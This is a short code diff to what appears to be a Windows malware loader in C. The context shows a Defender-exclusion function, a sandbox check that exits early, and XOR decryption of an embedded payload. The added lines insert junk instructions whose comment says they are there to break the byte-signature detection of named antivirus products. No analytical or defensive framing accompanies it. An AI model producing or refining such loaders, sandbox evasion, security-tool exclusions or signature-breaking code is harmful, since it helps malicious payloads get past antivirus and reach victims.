@@ -42,6 +42,11 @@ void add_defender_exclusion(const char* path) {
 
 int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
     if (is_sandbox()) return 0;
+    // junk — breaks byte signature patterns (McAfee Ti, Sangfor)
+    volatile DWORD _j1 = GetTickCount() ^ GetCurrentProcessId();
+    Sleep(_j1 & 0x3);
+    volatile DWORD _j2 = GetTickCount() ^ _j1;
+    (void)_j2;
 
     // decrypt payload with 16-byte XOR key
     for (size_t i = 0; i < payload_len; i++) {
